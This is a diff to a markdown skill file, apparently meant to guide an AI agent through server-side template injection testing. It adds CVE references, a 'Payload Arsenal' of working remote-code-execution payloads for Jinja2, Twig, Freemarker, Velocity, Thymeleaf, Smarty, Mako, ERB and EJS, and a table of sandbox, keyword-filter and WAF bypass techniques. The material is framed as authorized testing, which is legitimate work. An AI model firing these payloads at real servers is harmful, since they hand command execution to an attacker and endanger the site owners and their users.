@@ -1,7 +1,7 @@
 ---
 name: godmode-ssti
 description: "Server-side template injection for authorized web testing: detect, fingerprint, and exploit SSTI to RCE across Jinja2, Twig, Freemarker, Velocity, Pebble, Smarty, Mako, ERB/Slim, Thymeleaf+SpEL, Handlebars, and Expression Language engines. Covers the polyglot detection funnel, per-engine fingerprinting via differential math/error output, engine-specific RCE primitives, sandbox escapes (Jinja2 attr/str.format, Twig filter/map, Freemarker Execute/ObjectConstructor), blind SSTI via OAST and timing, and the line between CSTI (client) and SSTI (server). Load when a user-controlled value is rendered by a server-side template — name/profile fields, email/PDF/report templates, subject lines, error pages, filename rendering, or any `{{ }}`/`${ }`/`#{ }`/`<%= %>` reflection."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / Template engine"
@@ -77,6 +77,25 @@ sources:
     url: "https://arxiv.org/html/2405.01118v1"
     date: "2024-05"
     kind: research
+  - title: "NVD — CVE-2025-59340 (Jinjava sandbox bypass → arbitrary Java class instantiation)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-59340"
+    date: "2025-09"
+    kind: cve
+  - title: "Reversing CVE-2026-25526: Jinjava sandbox bypass → arbitrary file read"
+    url: "https://av4nth1ka.github.io/jinjava-rce-cve-2026-25526"
+    date: "2026"
+    kind: writeup
+  - title: "GitLab Advisory DB — Jinja2 CVE-2025-27516 (attr filter sandbox breakout, fixed 3.1.6)"
+    url: "https://advisories.gitlab.com/pkg/pypi/jinja2/CVE-2025-27516/"
+    date: "2025-03"
+    kind: advisory
+  - title: "Snyk — EJS template RCE (prototype-pollution-gated; fixed 3.1.7+/3.1.10+)"
+    url: "https://security.snyk.io/package/npm/ejs"
+    kind: advisory
+  - title: "LinuxSecurity — Handlebars SSTI server code execution (2025)"
+    url: "https://linuxsecurity.com/news/server-security/handlebars-ssti-server-code"
+    date: "2025"
+    kind: writeup
   - title: "HackTricks — SSTI (Server Side Template Injection)"
     url: "https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection"
     kind: research
@@ -246,6 +265,40 @@ ${__import__('os').popen('id').read()}
 
 ---
 
+## Payload Arsenal
+
+The per-engine RCE primitives above cover the main path. The **exhaustive set** — the full detection funnel, every fingerprint probe, multiple RCE gadget chains per engine (Jinja2, Twig, Freemarker, Velocity, Pebble, Smarty, Mako, ERB/Slim, Thymeleaf+SpEL, Handlebars, Nunjucks, Pug, EJS, Mustache, Razor, Jinjava, Groovy/GString, Go `text/template`), sandbox-escape chains, and blind/OAST variants — is in [`arsenal.md`](arsenal.md). **Detect → fingerprint → pick the engine's gadget**; gadgets are version-pinned, so verify against the target build and prefer stable gadgets over subclass-index ones.
+
+```text
+# DETECT (does input reach a parser?)  then confirm server-side evaluation:
+${{<%[%'"}}%\
+{{7*7}} ->49 (Jinja2/Twig/Nunjucks)   ${7*7} ->49 (Freemarker/Velocity/EL/Thymeleaf)
+<%= 7*7 %> ->49 (ERB/EJS)             #{7*7} ->49 (Ruby slim / JSF EL)   @(7*7) ->49 (Razor)
+# SPLIT brace engines
+{{7*'7'}} -> 49 Jinja2 | 7777777 Twig
+```
+```python
+# Jinja2 (stable gadgets, no brittle subclass index)
+{{ cycler.__init__.__globals__.os.popen('id').read() }}
+{{ lipsum.__globals__.os.popen('id').read() }}
+{{ request.application.__globals__.__builtins__.__import__('os').popen('id').read() }}
+{{ config.__class__.__init__.__globals__['os'].popen('id').read() }}
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+```
+```text
+Twig (PHP):   {{ ['id']|map('system')|join }}      {{ ['id']|filter('system') }}
+Freemarker:   ${"freemarker.template.utility.Execute"?new()("id")}
+Velocity:     #set($e="e")$e.getClass().forName("java.lang.Runtime").getMethod("getRuntime",null).invoke(null,null).exec("id")
+Thymeleaf:    __${T(java.lang.Runtime).getRuntime().exec('id')}__::.x
+Smarty:       {system('id')}
+Mako:         ${__import__('os').popen('id').read()}
+ERB:          <%= `id` %>
+EJS:          <%= global.process.mainModule.require('child_process').execSync('id') %>
+Jinjava:      {{''.getClass().forName('java.lang.Runtime')...}}  # see CVE-2025-59340 / 2026-25526 in arsenal.md
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Keep dated and sourced; verify fix versions against vendor release notes before reporting.
@@ -254,11 +307,17 @@ Keep dated and sourced; verify fix versions against vendor release notes before 
 |---|---|---|---|
 | 2025-03 | **CVE-2025-27516 — Jinja2 `attr` filter sandbox breakout** | Jinja2 < 3.1.6 (SandboxedEnvironment) | `|attr` reached `str.format`, escaping the sandbox to call methods — NVD |
 | 2024-12 | **CVE-2024-56201 — Jinja2 compiler sandbox bypass** | Jinja2 < 3.1.5 | Attacker controlling both template *content* and *filename* runs arbitrary Python — NVD |
+| 2025-09 | **CVE-2025-59340 — Jinjava sandbox bypass → arbitrary Java class instantiation** | Jinjava (HubSpot's Java Jinja port) < 2.8.1 | Escapes the sandbox to instantiate arbitrary Java classes; chainable to RCE — NVD/vendor |
+| 2026 | **CVE-2026-25526 — Jinjava sandbox bypass → arbitrary file read** | Jinjava 2.8.0–2.8.2 (fixed 2.8.3) | Separate sandbox bypass; template author reads arbitrary server files — patch-diff writeup |
+| 2025-12 | **CVE-2025-66294 — Grav RCE via Twig sandbox bypass** | Grav CMS (see advisory for fixed version) | Twig sandbox escape → RCE — vendor advisory (confirm version in NVD) |
+| 2026 | **CVE-2026-9558 — Mautic Twig templates rendered without a sandbox** | Mautic | User Twig rendered unsandboxed → SSTI/RCE — advisory |
+| ongoing | **EJS RCE (prototype-pollution-gated)** | EJS < 3.1.7 (hardened 3.1.10+) | `options`/`settings` injection reaches `compile`; exploitable when the app also has prototype pollution — Snyk |
+| 2025 | **Handlebars SSTI** | node Handlebars (fixed 4.7.10) | Untrusted template + allowed prototype methods/helper → code reach — advisories |
 | 2024 | **SSTI research resurgence** (Grav Twig sandbox bypass, OpenMetadata Freemarker RCE CVE-2024-21624, etc.) | multiple Java/PHP engines | New sandbox escapes and SSTI→RCE chains — Check Point Research 2024 |
 | 2024-05 | **Template-engine danger survey** (RCE paths catalogued per engine) | Jinja2/Twig/Freemarker/Velocity/… | Systematic map of escape primitives — arXiv 2405.01118 |
 | ongoing | **Blind SSTI via email/PDF/report generators** | any server that renders user data into templated docs | OAST confirmation; payload fires in a back-end render — PortSwigger |
 
-Before citing any CVE, confirm the number and affected versions against NVD/the vendor — never guess.
+Before citing any CVE, confirm the number and affected versions against NVD/the vendor — never guess. Several 2025–2026 CVE numbers for CMS/library SSTI differ across trackers; verify in NVD. The Jinja2 sandbox CVEs (`2024-56201` < 3.1.5, `2025-27516` < 3.1.6) and the Jinjava CVEs confirm the rule: **sandboxes get escaped — keep them patched and treat them as defense-in-depth, not a guarantee.**
 
 ---
 
@@ -280,20 +339,18 @@ A unique subdomain per payload lets you attribute a delayed callback (e.g. a que
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
 
-```python
-# Jinja2: dodge blocked dots/keywords with attribute/item access and string building
-{{ request['application']['__globals__']['__builtins__']['__import__']('os')['popen']('id')['read']() }}
-{{ ()|attr('\x5f\x5fclass\x5f\x5f') }}                 # hex-escaped dunder
-{{ ''['\x5f\x5fclass\x5f\x5f'] }}
-# concatenate forbidden words
-{% set a='po'~'pen' %}...
-# Twig: filter() / map() when system/exec are filtered as direct calls
-{{ ['id']|filter('system') }}
-```
+Each bypass is tied to the defense it defeats. The **full playbook** — keyword/char/dot filter evasion per engine, string-building, attribute/item-access dunder chains, sandbox-escape chains (Jinja2 `attr`→`str.format`, `|format`, cycler/lipsum routes, the recent CVE escapes; Twig sandbox policy bypass; Freemarker resolver bypass), and WAF evasion — is in [`bypasses.md`](bypasses.md). Match to the observed filter (keyword strip vs char block vs engine sandbox). Cross-surface WAF evasion lives in `godmode-waf-bypass`.
 
-Match bypasses to the observed filter (keyword strip vs char block vs sandbox). Full set in `godmode-waf-bypass`.
+| Defense in place | Bypass class |
+|---|---|
+| keyword block (`os`,`system`,`popen`,`class`) | string concat (`'po'~'pen'`), attribute/item access, `|attr`, reflection by name |
+| char block (dots / quotes / underscores) | hex-escaped dunders `\x5f\x5f`, item access `['...']`, `request`/`cycler` indirection |
+| direct-call filter (Twig `system` blocked) | `|filter('system')`, `|map('system')`, `registerUndefinedFilterCallback` |
+| **engine sandbox** (Jinja2 SandboxedEnvironment, Twig sandbox, Freemarker resolver) | `attr`→`str.format` (CVE-2025-27516), compiler/filename route (CVE-2024-56201), Jinjava escapes (CVE-2025-59340/2026-25526), Twig policy bypass, Freemarker `TemplateClassResolver` gaps |
+| output encoding only (no RCE blocked, data leaked) | `{{config}}`/`{{settings}}` config dump, error-based leakage |
+| WAF signature on `{{`/`${`/`<%` | encoding, alternate delimiters, whitespace, split across params |
 
 ---
 
@@ -354,6 +411,8 @@ python3 sstimap.py -u 'https://target/?name=*'        # or tplmap
 - OWASP WSTG — Testing for SSTI — https://owasp.org
 - PayloadsAllTheThings — SSTI — https://github.com/swisskyrepo/PayloadsAllTheThings
 - Check Point Research — SSTI (2024) — https://research.checkpoint.com/2024/server-side-template-injection-transforming-web-applications-from-assets-to-liabilities/
-- CVEs — CVE-2025-27516, CVE-2024-56201 (Jinja2 sandbox escapes) — see NVD
+- CVEs — CVE-2025-27516, CVE-2024-56201 (Jinja2 sandbox escapes); CVE-2025-59340, CVE-2026-25526 (Jinjava); CVE-2025-66294 (Grav/Twig); CVE-2026-9558 (Mautic/Twig) — see NVD/vendor
+- EJS RCE (Snyk) — https://security.snyk.io/package/npm/ejs ; Handlebars SSTI (2025)
 - arXiv 2405.01118 — template-engine danger survey — https://arxiv.org/html/2405.01118v1
+- Companion files in this skill folder: `arsenal.md` (full per-engine RCE gadgets + sandbox escapes), `bypasses.md` (full filter/sandbox/WAF bypasses)
 - HackTricks — SSTI — https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection
